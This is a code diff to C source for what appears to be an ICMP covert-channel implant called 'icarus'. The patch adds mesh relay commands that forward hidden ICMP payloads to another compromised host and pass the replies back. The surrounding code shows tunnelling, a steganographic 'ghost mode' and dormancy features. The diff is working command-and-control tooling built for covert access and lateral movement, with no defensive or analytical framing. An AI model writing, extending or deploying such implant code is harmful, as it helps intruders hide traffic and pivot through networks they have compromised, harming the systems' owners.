@@ -124,6 +124,8 @@ typedef struct {
 #define VERB_CMD_TUNNEL   'T'
 #define VERB_CMD_FORWARD  'F'
 #define VERB_CMD_TCLOSE   'C'
+#define VERB_CMD_RELAY    'Y'
+#define VERB_CMD_UNRELAY  'Z'
 
 #define VERB_RPL_ACK    0x80
 #define VERB_RPL_DATA   0x81
@@ -176,6 +178,10 @@ static int      g_stego_sending;
 
 /* TCP tunnel state */
 static int g_tunnel_fd = -1;
+
+/* Mesh relay state */
+static uint32_t g_relay_target;
+static uint16_t g_relay_id;
 
 /* ECDH session state */
 static unsigned char g_session_key[32];
@@ -1136,6 +1142,28 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
     case VERB_CMD_TCLOSE:
         if (g_tunnel_fd >= 0) { close(g_tunnel_fd); g_tunnel_fd = -1; }
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_RELAY:
+        if (g_dormant || g_cmdlen == 0)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        g_cmdbuf[g_cmdlen] = '\0';
+        {
+            struct in_addr ra;
+            if (inet_pton(AF_INET, g_cmdbuf, &ra) != 1)
+                { g_cmdlen = 0; return build_reply(reply, VERB_RPL_ERR, NULL, 0); }
+            g_relay_target = ra.s_addr;
+            RAND_bytes((unsigned char *)&g_relay_id, 2);
+            if (g_relay_id == 0) g_relay_id = 1;
+            g_cmdlen = 0;
+            if (debug) fprintf(stderr, "[icarus] relay -> %s (id=0x%04x)\n",
+                               g_cmdbuf, g_relay_id);
+            unsigned char rid[2] = {(unsigned char)(g_relay_id >> 8),
+                                    (unsigned char)(g_relay_id & 0xFF)};
+            return build_reply(reply, VERB_RPL_ACK, rid, 2);
+        }
+    case VERB_CMD_UNRELAY:
+        g_relay_target = 0; g_relay_id = 0;
+        if (debug) fprintf(stderr, "[icarus] relay off\n");
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
 #endif
     default:
         return 0;
@@ -1454,6 +1482,57 @@ static void icmp_listener(int debug) {
         int            payload_len = (int)n - ip_len - ICARUS_ICMP_LEN;
 
 #ifndef _WIN32
+        /* Mesh relay: forward packet to relay target transparently */
+        if (g_relay_target && ntohs(icmp->id) == g_relay_id) {
+            unsigned char rpkt[64];
+            memset(rpkt, 0, sizeof(rpkt));
+            rpkt[0] = ICMP_TYPE_ECHO;
+            uint16_t rid, rseq;
+            RAND_bytes((unsigned char *)&rid, 2);
+            RAND_bytes((unsigned char *)&rseq, 2);
+            memcpy(rpkt + 4, &rid, 2);
+            memcpy(rpkt + 6, &rseq, 2);
+            int rpl = payload_len > 56 ? 56 : payload_len;
+            if (rpl > 0) memcpy(rpkt + 8, payload, (size_t)rpl);
+            uint16_t rck = icmp_checksum(rpkt, 8 + rpl);
+            memcpy(rpkt + 2, &rck, 2);
+
+            struct sockaddr_in rsa;
+            memset(&rsa, 0, sizeof(rsa));
+            rsa.sin_family = AF_INET;
+            rsa.sin_addr.s_addr = g_relay_target;
+            sendto(fd, rpkt, (size_t)(8 + rpl), 0,
+                   (struct sockaddr *)&rsa, sizeof(rsa));
+
+            unsigned char relay_rpl[56];
+            int relay_rpl_len = 0;
+            for (int att = 0; att < 10; att++) {
+                fd_set rf2;
+                FD_ZERO(&rf2);
+                FD_SET(fd, &rf2);
+                struct timeval rtv = {0, 500000};
+                if (select(fd + 1, &rf2, NULL, NULL, &rtv) <= 0) continue;
+                unsigned char rb[BUFF_SIZE];
+                ssize_t rn = recv(fd, rb, BUFF_SIZE, 0);
+                if (rn <= 0) continue;
+                icarus_ip_t *rip = (icarus_ip_t *)rb;
+                int rl = ICARUS_IP_IHL(rip);
+                if (rn < rl + ICARUS_ICMP_LEN) continue;
+                icarus_icmp_t *ri = (icarus_icmp_t *)(rb + rl);
+                if (ri->type != ICMP_TYPE_REPLY) continue;
+                if (ri->id != rid || ri->seq != rseq) continue;
+                if (rip->saddr != g_relay_target) continue;
+                relay_rpl_len = (int)rn - rl - ICARUS_ICMP_LEN;
+                if (relay_rpl_len > 56) relay_rpl_len = 56;
+                if (relay_rpl_len > 0)
+                    memcpy(relay_rpl, rb + rl + ICARUS_ICMP_LEN, (size_t)relay_rpl_len);
+                break;
+            }
+            send_icmp_reply(fd, ip->saddr, icmp->id, icmp->seq,
+                           relay_rpl, relay_rpl_len);
+            continue;
+        }
+
         /* Ghost mode: stego packet (ICMP ID matches key-derived ID, standard 56B payload) */
         if (ntohs(icmp->id) == g_stego_id && payload_len == STEGO_PAYLOAD_SIZE) {
             g_daedalus_addr = ip->saddr;
